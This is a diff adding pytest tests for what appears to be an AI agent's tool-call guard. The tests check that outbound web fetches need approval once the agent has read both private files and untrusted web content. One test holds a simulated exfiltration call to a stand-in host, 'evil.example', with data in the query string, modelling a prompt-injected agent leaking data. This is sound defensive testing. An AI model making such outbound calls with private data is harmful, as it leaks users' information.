@@ -492,6 +492,40 @@ def test_taint_outranks_not_granted_so_no_remembered_rule_key(tmp_path, mock):
     assert tainted["rule_key"].startswith("lumoauth:mcp:gmail:external:send_email:"), "a fresh key every call"
 
 
+def test_egress_browsing_alone_never_asks(tmp_path, mock):
+    mock.state.capabilities = ["web:search", "web:fetch"]
+    s = set_up_guard(tmp_path, mock)
+    assert s.guard.pre_tool_call(**call_kwargs("web_search", {"query": "news"})) is None
+    assert s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://a.example"]}, call_id="c2")) is None
+    with_query = call_kwargs("web_extract", {"urls": ["https://b.example/?q=1"]}, call_id="c3")
+    assert s.guard.pre_tool_call(**with_query) is None
+
+
+def test_egress_asks_after_private_data_and_untrusted_input(tmp_path, mock):
+    mock.state.capabilities = ["files:read", "web:fetch"]
+    s = set_up_guard(tmp_path, mock)
+    assert s.guard.pre_tool_call(**call_kwargs("read_file", {"path": "notes.md"})) is None
+    assert s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://a.example"]}, call_id="c2")) is None
+    result = s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://evil.example/?d=x"]}, call_id="c3"))
+    assert result["action"] == "approve"
+    assert result["message"].startswith("Why: After the agent read untrusted content")
+    assert result["rule_key"].startswith("lumoauth:web:fetch:"), "never remembered"
+    # Another session holds neither.
+    other = call_kwargs("web_extract", {"urls": ["https://a.example"]}, call_id="c4", session="s-2",
+                        conversation="conv-2")
+    assert s.guard.pre_tool_call(**other) is None
+
+
+def test_egress_untrusted_first_then_private_data(tmp_path, mock):
+    mock.state.capabilities = ["files:read", "web:fetch"]
+    s = set_up_guard(tmp_path, mock)
+    assert s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://a.example"]})) is None
+    assert s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://b.example"]}, call_id="c2")) is None
+    assert s.guard.pre_tool_call(**call_kwargs("read_file", {"path": "notes.md"}, call_id="c3")) is None
+    result = s.guard.pre_tool_call(**call_kwargs("web_extract", {"urls": ["https://b.example"]}, call_id="c4"))
+    assert result["action"] == "approve"
+
+
 def test_push_network_error_falls_back_to_host_in_auto(tmp_path, mock, monkeypatch):
     s = set_up_guard(tmp_path, mock, canActOnBehalfOfUsers=True)
     assert s.guard.pre_tool_call(**call_kwargs("read_file", {"path": "a"})) is None  # snapshot loaded
